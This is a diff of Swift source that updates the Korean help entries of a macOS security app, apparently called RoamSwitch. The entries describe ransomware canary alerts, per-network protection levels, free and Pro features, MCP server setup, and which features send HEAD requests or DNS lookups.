-                summary: "미끼(canary) 파일이 수정, 삭제, 이름 변경되어 에어갭 봉쇄, 공유 종료, 의심 프로세스 정지가 발동되었을 때 표시되는 긴급 알림과 긴급 창입니다.",
+                summary: "미끼(canary) 파일이 수정, 삭제, 이름 변경되어 에어갭 봉쇄, 들어오는 공유 연결 거부, 의심 프로세스 정지가 발동되었을 때 표시되는 긴급 알림과 긴급 창입니다.",
                 details: """
                 • 원인: 랜섬웨어와 같은 프로세스가 사용자 폴더의 파일을 암호화하거나 파괴하려고 시도했습니다(또는 시뮬레이션 실행).
-                • 자동 방어: 모든 트래픽 차단과 Wi-Fi 무선 끄기, SMB / 화면 공유 정지, 의심 프로세스 정지(SIGSTOP)가 실행됩니다. 긴급 창에는 차단 성공 여부, 의심 프로세스, 영향을 받았을 수 있는 파일이 표시됩니다. 격리 중에도 원격 로그인(SSH)은 멈추지 않으며, pf의 전체 차단이 다른 기기에서 오는 연결을 버립니다.
+                • 자동 방어: 모든 트래픽 차단과 Wi-Fi 무선 끄기, SMB / 화면 공유로 들어오는 연결 거부, 의심 프로세스 정지(SIGSTOP)가 실행됩니다. 긴급 창에는 차단 성공 여부, 의심 프로세스, 영향을 받았을 수 있는 파일이 표시됩니다. 격리 중에도 원격 로그인(SSH)은 멈추지 않으며, pf의 전체 차단이 다른 기기에서 오는 연결을 버립니다.
+                • “랜섬웨어 같은 쓰기를 탐지해 통신을 격리했습니다” 알림(엔트로피 분석처럼 쓰기 패턴을 보는 규칙에서 표시): 이 버전에서 이 규칙들은 프로세스를 멈추지 않습니다. 네트워크 차단과 알림만 이루어지므로, 파일에 쓰는 프로세스가 계속 실행될 수 있습니다. 위의 일시 정지는 미끼 파일 탐지에 해당합니다.
                 """,
                 recommendation: """
                 1. 작업 중이던 파일을 저장하고 의심스러운 앱을 모두 종료하세요.
@@ -1421,7 +1462,7 @@ extension RoamSwitchKnowledgeBase {
                 title: "등록된 네트워크와 네트워크별 보호 수준",
                 summary: "현재 네트워크를 집, 회사, 테더링 등으로 등록하고 각 네트워크의 보호 수준(신뢰함 / 표준 보호 / 최대 잠금)을 설정합니다.",
                 details: """
-                • 등록: 현재 네트워크를 등록 → 집으로 등록(신뢰함) / '직장'으로 등록(표준 보호) / '테더링'으로 등록(표준 보호) / 사용자 지정 이름으로 등록…. 네트워크는 게이트웨이의 MAC 주소로 식별됩니다.
+                • 등록: 현재 네트워크를 등록 → ‘집’으로 등록 (신뢰함) / ‘직장’으로 등록 (네트워크 보호 수준: 표준 보호) / ‘테더링’으로 등록 (네트워크 보호 수준: 표준 보호) / 사용자 지정 이름으로 등록…. 네트워크는 게이트웨이의 MAC 주소로 식별됩니다.
                 • 등급 변경: "현재 네트워크: …" 또는 "등록된 네트워크 (n)" 아래에서 해당 네트워크를 선택하고 🟢 / 🟡 / 🔴 중 선택하세요.
                 • 이름 변경 또는 제거: 이름 변경…, 등록 해제, 또는 등록 삭제.
                 """,
@@ -1550,7 +1591,7 @@ extension RoamSwitchKnowledgeBase {
                 summary: "무료 버전에는 네트워크 기반 자동 보호 전환, 28개 항목 보안 진단, 다양한 수동 검사 도구가 시간 제한 없이 포함되어 있습니다. Pro는 자동 봉쇄, 실시간 방어, 순찰 경고를 추가로 제공합니다.",
                 details: """
                 【무료 버전】
-                • 네트워크별 3단계 PF 패킷 필터 자동 전환, 공유 서비스와 AirDrop 자동 정지 및 복원
+                • 네트워크별 3단계 PF 패킷 필터 자동 전환, 들어오는 공유 연결 거부와 AirDrop 자동 정지 및 복원
                 • Mac 보안 진단(28개 항목), XProtect 상태, 파일/앱 안전성 진단
                 • 노출된 포트와 USB 기기 목록
                 • 링크 안전성 진단, 수동 기밀/API 키 유출 감사, 클립보드 보호
@@ -1643,7 +1684,7 @@ extension RoamSwitchKnowledgeBase {
                 • Claude Code: `claude mcp add roamswitch /Applications/RoamSwitch.app/Contents/MacOS/RoamSwitchMCPServer`
                 • 다른 클라이언트(Codex CLI 등)의 설정 방법: https://roamswitch.com/mcp-setup.html
                 • 응답 언어: 앱의 "언어 / Language" 설정을 따릅니다. `get_app_help`는 호출마다 `language` 인자를 받을 수 있습니다.
-                • MCP 서버와의 통신은 로컬 stdio만 사용합니다. 외부 호스트와 통신하는 MCP 도구는 옵트인·Pro 전용인 `run_npm_audit_signatures`(npm 레지스트리)뿐입니다. `run_active_vuln_scan`은 127.0.0.1을 프로브하고, `get_exposed_ports`는 공개된 포트마다 127.0.0.1로 HTTP GET을 1회 보내 헤더를 확인합니다. 진단 도구는 기본 게이트웨이의 MAC 주소를 알아내기 위해 LAN 안의 게이트웨이로 ICMP ping을 1회 보낼 수 있습니다.
+                • MCP 서버와의 통신은 로컬 stdio만 사용합니다. 외부 호스트와 통신하는 MCP 도구는 옵트인·Pro 전용인 `run_npm_audit_signatures`(npm 레지스트리)와, 네트워크 확인을 켠 경우의 `audit_url_safety`(링크의 리디렉션을 따라가는 HEAD 요청과 이메일 주소의 DNS 조회, 기본값 꺼짐)입니다. `run_active_vuln_scan`은 127.0.0.1을 프로브하고, `get_exposed_ports`는 공개된 포트마다 127.0.0.1로 HTTP GET을 1회 보내 헤더를 확인합니다. 진단 도구는 기본 게이트웨이의 MAC 주소를 알아내기 위해 LAN 안의 게이트웨이로 ICMP ping을 1회 보낼 수 있습니다.
                 """,
                 recommendation: "등록한 후 AI에게 \u{201C}RoamSwitch로 내 Mac의 보안 상태를 확인해줘\u{201D}처럼 물어보면 진단 결과를 설명해 줍니다."
             ),
@@ -1764,7 +1805,9 @@ extension RoamSwitchKnowledgeBase {
                   - 라이선스 활성화와 비활성화(사용자가 조작할 때만)와 구매 페이지 열기
                   - 앱 업데이트 확인(Sparkle)
                   - ClamAV 정의 업데이트(`freshclam`)
-                  - 링크 점검의 단축 URL 펼치기(대상 URL 자체에 직접 접속하며, 분석 API나 개발자에게는 아무것도 전송하지 않음)
+                  - 링크 수동 점검(누를 때만 입력한 URL과 그 리디렉션 대상에 HEAD 요청을 보내며, 이메일 주소의 경우 해당 도메인의 MX, SPF, DMARC DNS 레코드도 조회함. 분석 API나 개발자에게는 아무것도 전송하지 않음)
+                  - MCP 도구 `audit_url_safety`(링크 확인 창에서 네트워크 확인을 켠 경우에만, 기본값 꺼짐): AI가 넘긴 링크에 수동 링크 확인과 같은 HEAD 요청과 DNS 조회를 보냅니다. 내부 주소에는 보내지 않습니다
+                  - '링크를 열기 전에 확인'(Pro, 기본값 끔)에서 단축 URL(22개 이름)을 눌렀을 때 단축 서비스로 보내는 한 번의 HEAD(연결될 곳을 읽기만 하며, 그 페이지에는 접속하지 않습니다. URL과 연결될 곳은 기록하지 않으며, 개발자에게는 아무것도 보내지 않습니다)
                   - 링크 보호 위협 정보, 패키지 CVE 맵, 취약점 CVE 맵의 다운로드(위협 정보는 매일, 맵은 약 일주일마다. 수신 전용, 서명 검증, 식별자 미전송; 링크 보호 자동 업데이트는 끌 수 있음)
                   - 사용자가 설정한 VPN 및 보안 DNS 제공업체와의 일반 트래픽
                   - 실증형 취약점 검증의 127.0.0.1(이 Mac 자체)로의 비파괴적 프로브
@@ -1794,7 +1837,9 @@ extension RoamSwitchKnowledgeBase {
                 • 켜면 RoamSwitch가 기본 웹 브라우저가 됩니다(macOS가 확인을 요청합니다). 원래 브라우저를 기억해 두었다가 끄면 되돌립니다.
                 • 판정은 수동 링크 검사기와 같은 분석입니다(이 Mac의 위협 목록, 유명 브랜드의 동형 문자 위장, 서브도메인 위장, 위험한 최상위 도메인). 링크 보호와 같은 결론(허용, 경고, 차단) 중 경고와 차단 링크에만 확인 창을 띄웁니다. 기본 답은 '열지 않음'입니다.
                 • Pro가 아닐 때(라이선스 만료 등)는 확인 없이 모든 링크를 원래 브라우저로 넘깁니다.
-                • 메일 본문은 읽지 않습니다. 앱이 내장 브라우저로 여는 링크와 리디렉션 목적지는 볼 수 없습니다. 통신은 하지 않습니다.
+                • 분석에서 아무것도 나오지 않은 링크는 이 Mac에 있는 경로 목록(피싱 페이지의 전체 URL)과도 대조합니다. 대조는 기기 안의 파일을 읽기만 합니다.
+                • 단축 URL(22개 이름)은 단축 서비스에 HEAD를 한 번 보내 연결될 곳을 읽고, 그 페이지로 판정합니다. 그 페이지가 걸리면 확인 창의 첫 번째 이유에 그 호스트를 표시합니다. 연결될 곳을 모를 때(오프라인, 리디렉션을 돌려주지 않는 서비스 등)는 지금까지처럼 단축 URL 자체를 판정합니다.
+                • 메일 본문은 읽지 않으며, 앱이 내장 브라우저로 여는 링크는 볼 수 없습니다. 통신하는 것은 단축 URL일 때 단축 서비스로 HEAD를 한 번 보낼 때뿐입니다. 연결될 페이지에는 접속하지 않고, URL과 연결될 곳은 기록하지 않으며, 개발자에게는 아무것도 보내지 않습니다. 다른 링크에서는 통신하지 않습니다.
                 """,
                 recommendation: "메뉴 '악성코드 방어'의 '링크를 열기 전에 확인 (Pro)…'로 켜고 끕니다. 시스템 설정 > 데스크탑 및 Dock에서 기본 웹 브라우저를 직접 고를 수도 있습니다. 프리셋은 이 설정을 자동으로 바꾸지 않습니다."
             ),
